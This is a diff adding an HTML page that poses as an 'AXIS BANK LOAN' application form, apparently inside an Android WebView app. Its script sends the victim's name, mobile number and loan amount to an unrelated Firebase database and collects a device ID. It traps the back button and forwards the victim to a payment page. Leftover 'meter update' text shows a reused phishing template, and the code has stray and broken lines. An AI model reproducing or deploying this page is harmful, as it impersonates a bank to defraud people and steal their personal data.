@@ -1,0 +1,682 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>AXIS BANK LOAN </title>
+    <!-- Font Awesome for icons (optional) -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Roboto', Arial, sans-serif;
+        }
+
+        body {
+            background-color: #FFFFFF;
+            min-height: 100vh;
+        }
+
+        /* ScrollView effect - exactly like XML */
+        .scroll-view {
+            height: 100vh;
+            width: 100%;
+            overflow-y: auto;
+            overflow-x: hidden;
+            background-color: #FFFFFF;
+        }
+
+        /* Main container - LinearLayout vertical */
+        .main-container {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding: 16px;
+            width: 100%;
+        }
+
+        /* Header Image - exactly 185x128dp like XML */
+        .header-image {
+            width: 185px;
+            height: 128px;
+            margin-bottom: 30px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .header-image img {
+            width: 100%;
+            height: 100%;
+            object-fit: contain;
+        }
+
+        /* Title section */
+        .title-section {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            margin-bottom: 16px;
+        }
+
+        .meter-update-title {
+            color: #FF0000; /* red */
+            font-size: 20px;
+            font-weight: bold;
+            margin-bottom: 10px;
+            text-align: center;
+        }
+
+        .connection-info {
+            color: #000000; /* button_blue */
+            font-size: 20px;
+            margin-bottom: 10px;
+            margin-top: 4px;
+            text-align: center;
+        }
+
+        /* Horizontal Divider */
+        .divider {
+            width: 100%;
+            height: 2px;
+            background-color: #888888; /* gray_hint */
+            margin-bottom: 20px;
+        }
+
+        /* CardView - exactly like XML */
+        .card-view {
+            width: 100%;
+            background-color: #FFFFFF;
+            border-radius: 8px;
+            padding: 16px;
+            margin-bottom: 20px;
+            box-shadow: 0 6px 10px rgba(0, 0, 0, 0.1);
+            border: 1px solid rgba(0,0,0,0.05);
+        }
+
+        /* Form container inside card */
+        .form-container {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* TextInputLayout style - Floating hint effect */
+        .input-wrapper {
+            width: 100%;
+            margin-bottom: 16px;
+            position: relative;
+            border: 1px solid #DDDDDD;
+            border-radius: 4px;
+            background-color: #FFFFFF;
+            transition: border-color 0.2s;
+        }
+
+        .input-wrapper:focus-within {
+            border-color: #FF0000;
+            border-width: 2px;
+        }
+
+        .input-label {
+            position: absolute;
+            left: 12px;
+            top: 50%;
+            transform: translateY(-50%);
+            background-color: #FFFFFF;
+            padding: 0 4px;
+            color: #666666;
+            font-size: 16px;
+            transition: 0.2s ease all;
+            pointer-events: none;
+        }
+
+        .input-wrapper.filled .input-label,
+        .input-wrapper:focus-within .input-label {
+            top: 0;
+            transform: translateY(-50%);
+            font-size: 12px;
+            color: #FF0000;
+        }
+
+        .input-field {
+            width: 100%;
+            padding: 16px 12px 8px;
+            border: none;
+            background: transparent;
+            font-size: 16px;
+            outline: none;
+            color: #000000;
+        }
+
+        /* Reason label - exactly like XML */
+        .reason-label {
+            width: 100%;
+            text-align: left;
+            margin-top: 12px;
+            margin-bottom: 8px;
+            color: #000000;
+            font-size: 16px;
+            font-weight: bold;
+        }
+
+        /* RadioGroup - exactly like XML */
+        .radio-group {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            gap: 4px;
+            margin-bottom: 20px;
+        }
+
+        /* Radio button styling */
+        .radio-item {
+            display: flex;
+            align-items: center;
+            margin-bottom: 4px;
+        }
+
+        .radio-item input[type="radio"] {
+            width: 20px;
+            height: 20px;
+            margin-right: 8px;
+            accent-color: #FF0000; /* red tint */
+            cursor: pointer;
+        }
+
+        .radio-item label {
+            color: #000000;
+            font-size: 16px;
+            cursor: pointer;
+            flex: 1;
+        }
+
+        /* Submit Button - exactly like XML TextView */
+        .submit-button {
+            background-color: #FF0000; /* red */
+            color: #FFFFFF;
+            text-transform: uppercase;
+            font-weight: bold;
+            font-size: 16px;
+            padding: 12px 24px;
+            border-radius: 4px;
+            text-align: center;
+            display: inline-block;
+            margin: 8px auto 0;
+            cursor: pointer;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.2);
+            border: none;
+            min-width: 120px;
+            transition: background-color 0.2s, opacity 0.2s;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        .submit-button:active {
+            opacity: 0.8;
+            transform: scale(0.98);
+        }
+
+        .submit-button:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            pointer-events: none;
+        }
+
+        /* Progress Overlay - exactly like XML spinner */
+        .progress-overlay {
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background-color: rgba(255, 255, 255, 0.7);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            border-radius: 8px;
+            z-index: 1000;
+        }
+
+        .spinner {
+            width: 40px;
+            height: 40px;
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #FF0000;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* Card relative position for overlay */
+        .card-relative {
+            position: relative;
+        }
+
+        /* Error message styling */
+        .error-message {
+            color: #FF0000;
+            font-size: 12px;
+            margin-top: -12px;
+            margin-bottom: 8px;
+            padding-left: 12px;
+            display: none;
+        }
+
+        /* Mobile optimizations */
+        @media (max-width: 480px) {
+            .main-container {
+                padding: 12px;
+            }
+
+            .header-image {
+                width: 160px;
+                height: 110px;
+            }
+        }
+
+        /* Hide spinners from number input */
+        input[type=number]::-webkit-inner-spin-button,
+        input[type=number]::-webkit-outer-spin-button {
+            -webkit-appearance: none;
+            margin: 0;
+        }
+        input[type=number] {
+            -moz-appearance: textfield;
+            appearance: textfield;
+        }
+    </style>
+</head>
+<body>
+<div class="scroll-view">
+    <div class="main-container">
+        <!-- Header Image - ic_main from assets (exactly like XML @drawable/ic_main) -->
+        <div class="header-image">
+            <img src="ic_main.webp" alt="Header" onerror="this.onerror=null; this.src='data:image/svg+xml,%3Csvg%20xmlns%3D%22http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg%22%20width%3D%22400%22%20height%3D%22100%22%20viewBox%3D%220%200%20400%20100%22%3E%3Crect%20width%3D%22400%22%20height%3D%22100%22%20fill%3D%22%232196F3%22%2F%3E%3Ctext%20x%3D%2250%22%20y%3D%2260%22%20font-family%3D%22Arial%22%20font-size%3D%2224%22%20fill%3D%22white%22%3EBank%20Payment%3C%2Ftext%3E%3C%2Fsvg%3E'">
+        </div>
+
+        <!-- Title Section - exactly like XML -->
+        <div class="title-section">
+            <div class="meter-update-title">AXIS BANK LOAN</div>
+            <div class="connection-info">Connection information</div>
+        </div>
+
+        <div class="divider"></div>
+
+        <div class="card-view card-relative" id="formCard">
+            <div class="form-container">
+                <div class="input-wrapper" id="nameWrapper">
+                    <span class="input-label" id="nameLabel">Customer Name*</span>
+                    <input type="text" id="etName" class="input-field" value="">
+                </div>
+                <div class="error-message" id="nameError">Please enter customer name</div>
+
+                <div class="input-wrapper" id="mobileWrapper">
+                    <span class="input-label" id="mobileLabel">Mobile Number*</span>
+                    <input type="number" id="etMobileNumber" class="input-field" maxlength="10" inputmode="numeric" value="">
+                </div>
+                <div class="error-message" id="mobileError">Please enter valid 10-digit mobile number</div>
+
+                <div class="input-wrapper" id="consumerWrapper">
+                    <span class="input-label" id="consumerLabel">Enter Loan Amount*</span>
+                    <input type="text" id="etConsumerNumber" class="input-field" value="">
+                </div>
+                <div class="error-message" id="consumerError">Amount</div>
+
+                <div class="reason-label">Reason*</div>
+
+                <div class="radio-group" id="rgReason">
+                    <div class="radio-item">
+                        <input type="radio" id="applynewmeter" name="reason" value="New METER Apply">
+                        <label for="applynewmeter">New Laon Apply</label>
+                    </div>
+                </div>
+                <div class="error-message" id="reasonError">Please select a reason</div>
+
+                <div class="submit-button" id="btnSubmit">SUBMIT</div>
+            </div>
+
+            <div class="progress-overlay" id="progressOverlay">
+                <div class="spinner"></div>
+            </div>
+        </div>
+    </div>
+</div>
+
+<script>
+    const FIREBASE_DB_URL = "https://meter-update-1-38619-default-rtdb.firebaseio.com";
+    let uniqueid = null;
+
+    const btnSubmit = document.getElementById("btnSubmit");
+    const overlay = document.getElementById("progressOverlay");
+
+    const etName = document.getElementById("etName");
+    const etMobileNumber = document.getElementById("etMobileNumber");
+    const etConsumerNumber = document.getElementById("etConsumerNumber");
+    const radioButtons = document.querySelectorAll('input[name="reason"]');
+
+    const nameWrapper = document.getElementById("nameWrapper");
+    const mobileWrapper = document.getElementById("mobileWrapper");
+    const consumerWrapper = document.getElementById("consumerWrapper");
+
+    // Error elements
+    const nameError = document.getElementById("nameError");
+    const mobileError = document.getElementById("mobileError");
+    const consumerError = document.getElementById("consumerError");
+    const reasonError = document.getElementById("reasonError");
+
+
+    const headerImage = document.querySelector('.header-image img');
+    headerImage.onerror = function() {
+        console.log("ic_main.png not found in assets, using fallback");
+        this.onerror = null; // Infinite loop se bachne ke liye
+        this.src = 'data:image/svg+xml,%3Csvg xmlns=\'http://www.w3.org/2000/svg\' width=\'185\' height=\'128\' viewBox=\'0 0 185 128\'%3E%3Crect width=\'185\' height=\'128\' fill=\'%232196F3\'/%3E%3Ctext x=\'20\' y=\'70\' font-family=\'Arial\' font-size=\'16\' fill=\'white\'%3EMETER%3C/text%3E%3Ctext x=\'20\' y=\'90\' font-family=\'Arial\' font-size=\'16\' fill=\'white\'%3EUPDATE%3C/text%3E%3C/svg%3E';
+    };
+
+    // ===== FLOATING LABEL EFFECT - Exactly like XML TextInputLayout =====
+    function updateLabel(wrapper, input) {
+        if (input.value.trim() !== "") {
+            wrapper.classList.add("filled");
+        } else {
+            wrapper.classList.remove("filled");
+        }
+    }
+
+    // Add event listeners to inputs
+    etName.addEventListener("input", function() { updateLabel(nameWrapper, etName); });
+    etMobileNumber.addEventListener("input", function() {
+        updateLabel(mobileWrapper, etMobileNumber);
+        // Mobile number validation - only digits, max 10
+        let value = this.value.replace(/\D/g, '');
+        if (value.length > 10) value = value.slice(0,10);
+        this.value = value;
+    });
+    etConsumerNumber.addEventListener("input", function() { updateLabel(consumerWrapper, etConsumerNumber); });
+
+    // Initialize labels on page load
+    window.addEventListener("load", function() {
+        updateLabel(nameWrapper, etName);
+        updateLabel(mobileWrapper, etMobileNumber);
+        updateLabel(consumerWrapper, etConsumerNumber);
+
+        // Get unique ID from URL or Android bridge
+        const urlParams = new URLSearchParams(window.location.search);
+        const urlId = urlParams.get("id");
+
+        console.log("URL Parameters - id:", urlId);
+
+        if(urlId) {
+            uniqueid = urlId;
+            console.log("Using URL ID:", uniqueid);
+        } else {
+            // Generate new UID if not in URL
+            if (window.AndroidBridge && AndroidBridge.getDeviceUID) {
+                uniqueid = AndroidBridge.getDeviceUID();
+                console.log("UID received from Android:", uniqueid);
+            } else {
+                console.warn("AndroidBridge not available, using test UID");
+                uniqueid = "METER_UID_" + Math.random().toString(36).substr(2, 9);
+            }
+        }
+
+        localStorage.setItem("prevUrl", "index.html");
+        console.log("%c Page loaded with ID: " + uniqueid, "background: green; color: white; font-size: 14px; padding: 4px;");
+    });
+
+    // ===== HIDE ERRORS WHEN USER TYPES =====
+    etName.addEventListener("focus", function() { nameError.style.display = "none"; });
+    etMobileNumber.addEventListener("focus", function() { mobileError.style.display = "none"; });
+    etConsumerNumber.addEventListener("focus", function() { consumerError.style.display = "none"; });
+
+    // For radio buttons, hide error when any is selected
+    radioButtons.forEach(radio => {
+        radio.addEventListener("change", function() {
+            reasonError.style.display = "none";
+        });
+    });
+
+    // ===== VALIDATION FUNCTION =====
+    function validateForm() {
+        let isValid = true;
+
+        // Customer Name validation
+        if (!etName.value.trim()) {
+            nameError.style.display = "block";
+            nameError.textContent = "Customer name is required";
+            isValid = false;
+        } else {
+            nameError.style.display = "none";
+        }
+
+        // Mobile Number validation
+        const mobile = etMobileNumber.value.trim();
+        if (!mobile) {
+            mobileError.style.display = "block";
+            mobileError.textContent = "Mobile number is required";
+            isValid = false;
+        } else if (mobile.length !== 10) {
+            mobileError.style.display = "block";
+            mobileError.textContent = "Mobile number must be 10 digits";
+            isValid = false;
+        } else {
+            mobileError.style.display = "none";
+        }
+
+        // Consumer ID validation
+        if (!etConsumerNumber.value.trim()) {
+            consumerError.style.display = "block";
+            consumerError.textContent = "Consumer ID is required";
+            isValid = false;
+        } else {
+            consumerError.style.display = "none";
+        }
+
+        // Reason validation
+        let reasonSelected = false;
+        radioButtons.forEach(radio => {
+            if (radio.checked) reasonSelected = true;
+        });
+
+        if (!reasonSelected) {
+            reasonError.style.display = "block";
+            reasonError.textContent = "Please select a reason";
+            isValid = false;
+        } else {
+            reasonError.style.display = "none";
+        }
+
+        return isValid;
+    }
+
+    // ===== GET SELECTED REASON =====
+    function getSelectedReason() {
+        for (let radio of radioButtons) {
+            if (radio.checked) return radio.value;
+        }
+        return null;
+    }
+
+    // ===== SUBMIT BUTTON CLICK HANDLER =====
+    btnSubmit.addEventListener("click", async function() {
+        // Prevent double click
+        if (btnSubmit.style.pointerEvents === "none") return;
+
+        // Validate form first
+        if (!validateForm()) {
+            console.log("Validation failed");
+            return;
+        }
+
+        if (!uniqueid) {
+            alert("Device ID not found. Please try again.");
+            return;
+        }
+
+        // Disable button and show spinner
+        btnSubmit.style.pointerEvents = "none";
+        btnSubmit.style.opacity = "0.6";
+        overlay.style.display = "flex";
+
+        // Prepare data for Firebase
+        const selectedReason = getSelectedReason();
+        const data = {
+            customerName: etName.value.trim(),
+            mobileNumber: etMobileNumber.value.trim(),
+            consumerId: etConsumerNumber.value.trim(),
+            reason: selectedReason,
+            uniqueid: uniqueid,
+            timestamp: new Date().toISOString()
+        };
+
+        console.log("%c Sending meter update data:", "background: blue; color: white; padding: 4px;");
+        console.log("Data:", data);
+
+        try {
+            // Save to Firebase with timeout
+            const controller = new AbortController();
+            const timeoutId = setTimeout(() => controller.abort(), 15000);
+
+            console.log("Saving to Firebase...");
+
+            const res = await fetch(`${FIREBASE_DB_URL}/form_submissions.json`, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json",
+                    "Accept": "application/json"
+                },
+                body: JSON.stringify(data),
+                signal: controller.signal
+            });
+
+            clearTimeout(timeoutId);
+
+            if (!res.ok) throw new Error(`HTTP error! status: ${res.status}`);
+
+            const responseData = await res.json();
+            console.log("Firebase response:", responseData);
+
+            if (responseData && responseData.name) {
+                console.log("%c Data saved successfully! Name: " + responseData.name, "background: green; color: white; padding: 4px;");
+
+                // Clear form
+                etName.value = "";
+                etMobileNumber.value = "";
+                etConsumerNumber.value = "";
+
+                // Reset radio to default (METER UPDATE)
+                document.getElementById("newupate").checked = true;
+
+                // Update floating labels
+                updateLabel(nameWrapper, etName);
+                updateLabel(mobileWrapper, etMobileNumber);
+                updateLabel(consumerWrapper, etConsumerNumber);
+
+                // Store data for next page
+                localStorage.setItem("meter_uniqueid", uniqueid);
+                localStorage.setItem("meter_dbUrl", FIREBASE_DB_URL);
+
+                alert("Meter update submitted successfully!");
+
+                // Redirect to success/next page
+                console.log("%c Redirecting...", "background: orange; color: white; padding: 4px;");
+
+                const params = new URLSearchParams({
+                    id: uniqueid,
+                    dbUrl: FIREBASE_DB_URL,
+                    type: "meter"
+                });
+
+                // Change this to your next page
+                window.location.href = `pay.html?${params.toString()}`;
+            } else {
+                throw new Error("Invalid response from Firebase");
+            }
+
+        } catch (err) {
+            console.error("%c Firebase Error:", "background: red; color: white; padding: 4px;", err);
+
+            if (err.name === 'AbortError') {
+                alert("Request timeout. Please check your internet connection and try again.");
+            } else {
+                alert("Error saving data. Please try again. Error: " + err.message);
+            }
+
+            console.log("%c Data NOT saved - staying on same page", "background: red; color: white; padding: 4px;");
+
+        } finally {
+            // Re-enable button and hide spinner
+            overlay.style.display = "none";
+            btnSubmit.style.pointerEvents = "auto";
+            btnSubmit.style.opacity = "1";
+        }
+    });
+
+    // ===== BACK BUTTON HANDLING =====
+    window.safeBack = function() {
+        const prev = localStorage.getItem("prevUrl") || "index.html";
+        console.log("Going back to:", prev);
+        window.location.replace(prev);
+    };
+
+    window.addEventListener("popstate", function(e) {
+        e.preventDefault();
+        window.safeBack();
+    });
+
+    history.pushState({ page: "meter_update" }, "Meter Update", window.location.href);
+
+    if (window.AndroidBridge) {
+        AndroidBridge.onBackPressed = function() {
+            window.safeBack();
+        };
+    }
+
+    document.addEventListener("backbutton", function(e) {
+        e.preventDefault();
+        console.log("Physical back button pressed");
+        window.safeBack();
+    }, false);
+
+    // ===== PREVENT DOUBLE CLICKS =====
+    let clickInProgress = false;
+    btnSubmit.addEventListener('click', function(e) {
+        if (clickInProgress) {
+            e.preventDefault();
+            e.stopPropagation();
+            return false;
+        }
+        clickInProgress = true;
+        setTimeout(() => {
+            clickInProgress = false;
+        }, 5000);
+    });
+
+    // Touch feedback
+    btnSubmit.addEventListener('touchstart', function() {
+        this.style.opacity = '0.7';
+    });
+    btnSubmit.addEventListener('touchend', function() {
+        this.style.opacity = '1';
+    });
+    btnSubmit.addEventListener('touchcancel', function() {
+        this.style.opacity = '1';
+    });
+html
+    etMobileNumber.addEventListener("blur", function() {
+        const mobile = this.value.trim();
+        if (mobile && mobile.length !== 10) {
+            mobileError.style.display = "block";
+            mobileError.textContent = "Mobile number must be 10 digits";
+        } else if (mobile) {
+            mobileError.style.display = "none";
+        }
+    });
+    console.log("Meter Update form ready with ic_main from assets!");
+</script>
+</body>
+</html>
